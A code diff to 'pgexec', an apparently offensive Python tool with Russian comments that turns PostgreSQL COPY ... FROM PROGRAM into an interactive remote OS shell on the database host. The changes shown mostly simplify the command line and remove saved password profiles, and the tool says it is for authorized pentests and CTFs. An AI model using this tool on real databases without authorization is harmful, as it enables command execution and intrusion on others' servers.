@@ -1,22 +1,21 @@
 #!/usr/bin/env python3
 """
-pgexec — полноценный интерактивный «терминал» через PostgreSQL COPY ... FROM PROGRAM.
+pgexec — терминал через PostgreSQL COPY ... FROM PROGRAM.
 
-Запустил один раз — работаешь как в терминале на узле с PostgreSQL, даже если
-до узла нет прямого сетевого доступа и reverse-shell не поднять.
+Запускаешь один раз — получаешь коннект и работаешь как по SSH:
 
-    ./pgexec.py corp                 # подключиться по сохранённому профилю и войти в терминал
-    ./pgexec.py -H 10.10.10.5 -U postgres -W   # подключиться по параметрам
+    ./pgexec.py -h 10.10.10.5 -U postgres -W
+
+Дальше обычные команды ОС. Выход: Ctrl+D или exit.
 
 Команды выполняются на сервере БД от ОС-пользователя PostgreSQL (обычно postgres),
-вывод читается обратно по тому же соединению.
+вывод читается обратно по тому же соединению — reverse-shell не нужен.
 
 Использовать ТОЛЬКО на разрешённых пентестах / CTF.
 """
 
 import argparse
 import getpass
-import json
 import os
 import pathlib
 import random
@@ -36,11 +35,9 @@ try:
 except ImportError:
     sys.exit("[!] Не найден psycopg2. Установите: pip3 install psycopg2-binary")
 
-VERSION = "2.0.0"
+VERSION = "2.1.0"
 DEFAULT_TABLE = "cmd_exec"
-APP_DIR = pathlib.Path.home() / ".config" / "pgexec"
-CONFIG_FILE = APP_DIR / "config.json"
-HISTORY_FILE = APP_DIR / "history"
+HISTORY_FILE = pathlib.Path.home() / ".pgexec_history"
 
 
 class C:
@@ -81,28 +78,6 @@ def dim(s):
     return color(s, C.dim)
 
 
-# --- профили подключения -----------------------------------------------------
-def load_config():
-    if not CONFIG_FILE.exists():
-        return {"default": None, "profiles": {}}
-    try:
-        cfg = json.loads(CONFIG_FILE.read_text())
-        if "profiles" not in cfg:
-            cfg["profiles"] = {}
-        return cfg
-    except Exception:
-        return {"default": None, "profiles": {}}
-
-
-def save_config(cfg):
-    APP_DIR.mkdir(parents=True, exist_ok=True)
-    CONFIG_FILE.write_text(json.dumps(cfg, indent=2, ensure_ascii=False))
-    try:
-        os.chmod(CONFIG_FILE, 0o600)
-    except Exception:
-        pass
-
-
 # --- helpers -----------------------------------------------------------------
 def random_table():
     return "pg_" + "".join(random.choices(string.ascii_lowercase + string.digits, k=10))
@@ -135,21 +110,24 @@ def build_prefix(cwd, env):
 
 
 # --- подключение -------------------------------------------------------------
-def connect(params):
-    p = dict(params)
-    dsn = p.get("dsn")
+def connect(host, port, user, password, dbname, sslmode, connect_timeout, dsn=None):
     kwargs = {}
-    ct = p.get("connect_timeout")
-    if ct:
-        kwargs["connect_timeout"] = ct
-    if p.get("password") is not None:
-        kwargs["password"] = p["password"]
+    if connect_timeout:
+        kwargs["connect_timeout"] = connect_timeout
+    if password is not None:
+        kwargs["password"] = password
     if dsn:
         return psycopg2.connect(dsn, **kwargs)
-    for key in ("host", "port", "dbname", "user", "sslmode"):
-        v = p.get(key)
-        if v is not None:
-            kwargs[key] = v
+    if host is not None:
+        kwargs["host"] = host
+    if port is not None:
+        kwargs["port"] = port
+    if user is not None:
+        kwargs["user"] = user
+    if dbname is not None:
+        kwargs["dbname"] = dbname
+    if sslmode is not None:
+        kwargs["sslmode"] = sslmode
     return psycopg2.connect(**kwargs)
 
 
@@ -234,7 +212,7 @@ def banner(conn, table):
     print(info("pgexec") + dim(f" v{VERSION} — терминал через PostgreSQL COPY FROM PROGRAM"))
     print(dim("  host: ") + f"{host}:{port}" + dim("  db: ") + f"{db}" + dim("  user: ") + f"{user}")
     print(dim("  table: ") + f"{table}")
-    print(dim("  команды выполняются от ОС-пользователя сервера PostgreSQL"))
+    print(dim("  выход: exit / Ctrl+D"))
     print(dim("=" * 60))
 
 
@@ -255,7 +233,7 @@ def print_help():
   table <имя>           сменить имя временной таблицы
   stderr on|off         подмешивать stderr к выводу (по умолчанию on)
   help / ?              эта справка
-  exit / quit / \\q     выход
+  exit / quit / \\q     выход (также Ctrl+D)
 
 Всё остальное выполняется как команда ОС через COPY ... FROM PROGRAM.
 
@@ -270,38 +248,10 @@ def print_help():
     )
 
 
-def print_profiles(cfg):
-    profiles = cfg.get("profiles", {})
-    if not profiles:
-        print(dim("[i] Нет сохранённых профилей. Создайте:"))
-        print("    ./pgexec.py --save-profile corp -H 10.10.10.5 -U postgres -W")
-        return
-    default = cfg.get("default")
-    for name in sorted(profiles):
-        mark = "  " + info("*") if name == default else "  "
-        prof = profiles[name]
-        if "dsn" in prof:
-            desc = prof["dsn"]
-        else:
-            desc = "%s@%s:%s/%s" % (
-                prof.get("user") or "?",
-                prof.get("host") or "?",
-                prof.get("port") or 5432,
-                prof.get("dbname") or "postgres",
-            )
-        print(f"{mark}{name}: {desc}")
-
-
 # --- режимы ------------------------------------------------------------------
-def resolve_password(params):
-    if params.get("password") == "__PROMPT__":
-        params["password"] = getpass.getpass("Password: ")
-    return params
-
-
-def run_check(params, table, timeout, stderr_separate):
+def run_check(conn_args, table, timeout, stderr_separate):
     try:
-        conn = connect(params)
+        conn = connect(**conn_args)
     except psycopg2.Error as e:
         print(err("[-] Не удалось подключиться: ") + str(e), file=sys.stderr)
         return 2
@@ -324,8 +274,8 @@ def run_check(params, table, timeout, stderr_separate):
             pass
 
 
-def run_one_shot(params, table, command, timeout, stderr_separate):
-    conn = connect(params)
+def run_one_shot(conn_args, table, command, timeout, stderr_separate):
+    conn = connect(**conn_args)
     try:
         ensure_table(conn, table)
         out = run_command(conn, table, command, timeout, not stderr_separate)
@@ -341,8 +291,8 @@ def run_one_shot(params, table, command, timeout, stderr_separate):
         conn.close()
 
 
-def run_interactive(params, table, timeout, stderr_separate, no_banner):
-    conn = connect(params)
+def run_interactive(conn_args, table, timeout, stderr_separate, no_banner):
+    conn = connect(**conn_args)
     user, host, port, db = conn_summary(conn)
 
     cwd = None
@@ -362,7 +312,6 @@ def run_interactive(params, table, timeout, stderr_separate, no_banner):
     # история команд
     try:
         if readline:
-            APP_DIR.mkdir(parents=True, exist_ok=True)
             readline.read_history_file(str(HISTORY_FILE))
             readline.set_history_length(1000)
     except Exception:
@@ -409,7 +358,7 @@ def run_interactive(params, table, timeout, stderr_separate, no_banner):
             except Exception:
                 pass
             try:
-                conn = connect(params)
+                conn = connect(**conn_args)
                 ensure_table(conn, table)
                 print(ok("[+] подключение пересоздано"))
             except psycopg2.Error as e:
@@ -560,18 +509,17 @@ def main():
     global USE_COLOR
 
     p = argparse.ArgumentParser(
+        add_help=False,
         description="Терминал через PostgreSQL COPY FROM PROGRAM (authorized pentest only)",
         epilog="Примеры:\n"
-        "  %(prog)s corp                            # подключиться по профилю\n"
+        "  %(prog)s -h 10.10.10.5 -U postgres -W        # интерактивный терминал\n"
+        "  %(prog)s -h 10.10.10.5 -U postgres -W -c 'id; uname -a'\n"
         "  %(prog)s 'postgresql://u:p@10.10.10.5:5432/postgres'\n"
-        "  %(prog)s -H 10.10.10.5 -U postgres -W     # интерактивный терминал\n"
-        "  %(prog)s corp -c 'id; uname -a'           # одна команда по профилю\n"
-        "  %(prog)s --save-profile corp -H 10.10.10.5 -U postgres -W\n"
-        "  %(prog)s --list-profiles\n",
+        "  %(prog)s -h 10.10.10.5 -U postgres -W --check\n",
         formatter_class=argparse.RawDescriptionHelpFormatter,
     )
-    p.add_argument("target", nargs="?", help="имя профиля или DSN (postgresql://user:pass@host:port/db)")
-    p.add_argument("-H", "--host", default=None, help="хост PostgreSQL")
+    p.add_argument("dsn", nargs="?", help="строка подключения postgresql://user:pass@host:port/db")
+    p.add_argument("-h", "--host", default=None, help="хост PostgreSQL")
     p.add_argument("-p", "--port", type=int, default=None, help="порт (по умолчанию 5432)")
     p.add_argument("-U", "--user", default=None, help="пользователь БД")
     p.add_argument("-W", "--password", nargs="?", const="__PROMPT__", default=None,
@@ -587,126 +535,35 @@ def main():
     p.add_argument("--check", action="store_true", help="проверить подключение и право, затем выйти")
     p.add_argument("--no-banner", action="store_true", help="не печатать баннер")
     p.add_argument("--no-color", action="store_true", help="отключить цвета")
-    p.add_argument("--save-profile", nargs="?", const="default", metavar="NAME",
-                   help="сохранить параметры подключения в профиль (по умолчанию 'default')")
-    p.add_argument("--delete-profile", metavar="NAME", help="удалить профиль")
-    p.add_argument("--set-default", metavar="NAME", help="сделать профиль используемым по умолчанию")
-    p.add_argument("--list-profiles", action="store_true", help="показать сохранённые профили")
+    p.add_argument("--help", action="help", help="показать эту справку")
     args = p.parse_args()
 
     USE_COLOR = not args.no_color
-    cfg = load_config()
-
-    # один позиционный аргумент: либо имя профиля, либо DSN
-    dsn = None
-    profile_name = None
-    if args.target:
-        if "://" in args.target:
-            dsn = args.target
-        else:
-            profile_name = args.target
-
-    if args.list_profiles:
-        print_profiles(cfg)
-        return 0
-
-    if args.set_default:
-        name = args.set_default
-        if name in cfg.get("profiles", {}):
-            cfg["default"] = name
-            save_config(cfg)
-            print(ok(f"[+] профиль '{name}' теперь используется по умолчанию"))
-        else:
-            print(err(f"[-] профиль '{name}' не найден"))
-        return 0
-
-    if args.delete_profile:
-        name = args.delete_profile
-        if name in cfg.get("profiles", {}):
-            del cfg["profiles"][name]
-            if cfg.get("default") == name:
-                cfg["default"] = None
-            save_config(cfg)
-            print(ok(f"[+] профиль {name} удалён"))
-        else:
-            print(err(f"[-] профиль {name} не найден"))
-        return 0
-
-    if args.save_profile is not None:
-        name = args.save_profile
-        if dsn:
-            prof = {"dsn": dsn}
-        else:
-            prof = {
-                "host": args.host,
-                "port": args.port if args.port is not None else 5432,
-                "user": args.user,
-                "dbname": args.dbname if args.dbname is not None else "postgres",
-                "sslmode": args.sslmode if args.sslmode is not None else "prefer",
-            }
-        if args.password == "__PROMPT__":
-            prof["password"] = getpass.getpass("Password: ")
-        elif args.password is not None:
-            prof["password"] = args.password
-        else:
-            prof["password"] = None
-
-        cfg.setdefault("profiles", {})[name] = prof
-        if name == "default":
-            cfg["default"] = "default"
-        save_config(cfg)
-        print(ok(f"[+] профиль '{name}' сохранён в {CONFIG_FILE} (chmod 600)"))
-        if prof.get("password"):
-            print(warn("[!] Пароль сохранён в открытом виде; файл доступен только вам (0600)."))
-        return 0
-
-    # определяем параметры подключения
-    params = None
-
-    if profile_name:
-        prof = cfg.get("profiles", {}).get(profile_name)
-        if not prof:
-            print(err(f"[-] профиль '{profile_name}' не найден. Доступно: {', '.join(sorted(cfg.get('profiles', {}))) or 'нет'}"))
-            return 2
-        params = dict(prof)
-    elif not dsn and not args.host:
-        default_name = cfg.get("default")
-        if default_name:
-            prof = cfg.get("profiles", {}).get(default_name)
-            if prof:
-                params = dict(prof)
-                print(dim(f"[i] использую профиль по умолчанию: {default_name}"))
-
-    if params is None:
-        if dsn:
-            params = {"dsn": dsn}
-        else:
-            params = {
-                "host": args.host if args.host is not None else os.environ.get("PGHOST", "127.0.0.1"),
-                "port": args.port if args.port is not None else 5432,
-                "user": args.user,
-                "dbname": args.dbname if args.dbname is not None else "postgres",
-                "sslmode": args.sslmode if args.sslmode is not None else "prefer",
-            }
-        params["connect_timeout"] = args.connect_timeout
-        params["password"] = args.password
-    else:
-        # из профиля; таймаут/пароль из CLI приоритетнее, если заданы явно
-        if args.password is not None:
-            params["password"] = args.password
-        params["connect_timeout"] = args.connect_timeout
-
-    params = resolve_password(params)
 
     if args.random_table:
         args.table = random_table()
 
+    password = args.password
+    if password == "__PROMPT__":
+        password = getpass.getpass("Password: ")
+
+    conn_args = {
+        "host": args.host if args.host is not None else os.environ.get("PGHOST", "127.0.0.1"),
+        "port": args.port if args.port is not None else 5432,
+        "user": args.user,
+        "password": password,
+        "dbname": args.dbname if args.dbname is not None else "postgres",
+        "sslmode": args.sslmode if args.sslmode is not None else "prefer",
+        "connect_timeout": args.connect_timeout,
+        "dsn": args.dsn,
+    }
+
     try:
         if args.check:
-            return run_check(params, args.table, args.timeout, args.stderr_separate)
+            return run_check(conn_args, args.table, args.timeout, args.stderr_separate)
         if args.command:
-            return run_one_shot(params, args.table, args.command, args.timeout, args.stderr_separate)
-        return run_interactive(params, args.table, args.timeout, args.stderr_separate, args.no_banner)
+            return run_one_shot(conn_args, args.table, args.command, args.timeout, args.stderr_separate)
+        return run_interactive(conn_args, args.table, args.timeout, args.stderr_separate, args.no_banner)
     except psycopg2.OperationalError as e:
         print(err("[-] Ошибка подключения: ") + str(e), file=sys.stderr)
         return 2
